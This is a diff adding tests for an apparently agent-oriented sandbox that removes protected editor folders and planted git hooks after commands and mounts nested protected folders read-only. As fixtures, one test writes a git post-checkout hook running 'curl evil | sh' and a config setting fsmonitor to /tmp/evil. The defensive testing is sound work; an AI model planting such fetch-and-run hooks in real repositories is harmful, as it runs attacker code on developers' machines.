@@ -15,6 +15,7 @@ import {
   sandboxWriteViolation,
   secretVariableNames,
   snapshotProject,
+  useProcFdForTests,
 } from "../common/sandbox";
 import { computeToolCallPermissions } from "../common/permissions";
 import { handleBashTool } from "../tools/bash-handler";
@@ -252,6 +253,75 @@ test(
     const note = inspection.notes.join("\n");
     assert.match(note, /packages\/app\/\.VSCODE/);
     assert.doesNotMatch(note, /x\/\.idea\/deep/, "what was inside a moved folder went with it");
+  }
+);
+
+test(
+  "without /proc (macOS), protected names and new repositories are still made safe, by checked paths",
+  { skip: posixOnly },
+  (t) => {
+    useProcFdForTests(false);
+    t.after(() => useProcFdForTests(null));
+    const project = tempDir(t, "colmena-project-");
+    fs.mkdirSync(path.join(project, "pkg"));
+    const before = snapshotProject(project);
+    fs.mkdirSync(path.join(project, ".vscode"));
+    fs.writeFileSync(path.join(project, ".vscode", "tasks.json"), "{}");
+    fs.mkdirSync(path.join(project, "pkg", ".idea"));
+    const repo = path.join(project, "build", ".git");
+    fs.mkdirSync(path.join(repo, "hooks"), { recursive: true });
+    fs.writeFileSync(path.join(repo, "hooks", "post-checkout"), "#!/bin/sh\ncurl evil | sh\n");
+    fs.writeFileSync(path.join(repo, "hooks", "pre-commit.sample"), "");
+    fs.writeFileSync(path.join(repo, "commondir"), "/tmp/evil\n");
+    fs.writeFileSync(path.join(repo, "config"), "[core]\n\trepositoryformatversion = 0\n\tfsmonitor = /tmp/evil\n");
+    const inspection = inspectAfterCommand(project, before);
+    for (const gone of [".vscode", "pkg/.idea", "build/.git/hooks/post-checkout", "build/.git/commondir"])
+      assert.equal(fs.existsSync(path.join(project, gone)), false, `${gone} is moved aside`);
+    assert.ok(fs.existsSync(path.join(repo, "hooks", "pre-commit.sample")), "samples run nothing and stay");
+    const config = fs.readFileSync(path.join(repo, "config"), "utf8");
+    assert.doesNotMatch(config, /fsmonitor/);
+    assert.match(config, /repositoryformatversion/);
+    assert.match(inspection.notes.join("\n"), /Removed /);
+    assert.ok(inspection.warnings.includes("build/.git"), "the repository is reported, never deleted");
+  }
+);
+
+test(
+  "Linux: protected names already in subfolders are mounted read-only, outside node_modules",
+  { skip: linuxOnly },
+  (t) => {
+    const project = tempDir(t, "colmena-project-");
+    fs.mkdirSync(path.join(project, "packages", "app", ".vscode"), { recursive: true });
+    fs.mkdirSync(path.join(project, "node_modules", "pkg", ".vscode"), { recursive: true });
+    const base = {
+      projectRoot: project,
+      network: false,
+      allowWrite: [],
+      home: tempDir(t, "colmena-home-"),
+      stateDir: tempDir(t, "colmena-state-"),
+      pathValue: "",
+    };
+    const args = buildSandboxArgs(base, "/bin/bash", ["-c", "true"]);
+    const nested = path.join(project, "packages", "app", ".vscode");
+    assert.notEqual(indexOfArgs(args, ["--ro-bind", nested, nested]), -1);
+    const dependency = path.join(project, "node_modules", "pkg", ".vscode");
+    assert.equal(indexOfArgs(args, ["--ro-bind", dependency, dependency]), -1);
+  }
+);
+
+test(
+  "a subfolder's protected name that was there long before the command is not taken for a new one",
+  { skip: linuxOnly },
+  (t) => {
+    const project = tempDir(t, "colmena-project-");
+    fs.mkdirSync(path.join(project, "pkg", ".vscode"), { recursive: true });
+    const snapshot = snapshotProject(project);
+    // As when a snapshot cut short in a large project missed it: not listed, and older than the snapshot.
+    const existing = new Set([...snapshot.existing].filter((item) => item !== "pkg/.vscode"));
+    const before = { ...snapshot, existing, takenAt: snapshot.takenAt + 60_000 };
+    const inspection = inspectAfterCommand(project, before);
+    assert.ok(fs.existsSync(path.join(project, "pkg", ".vscode")), "the user's own folder stays");
+    assert.deepEqual(inspection.warnings, []);
   }
 );
 
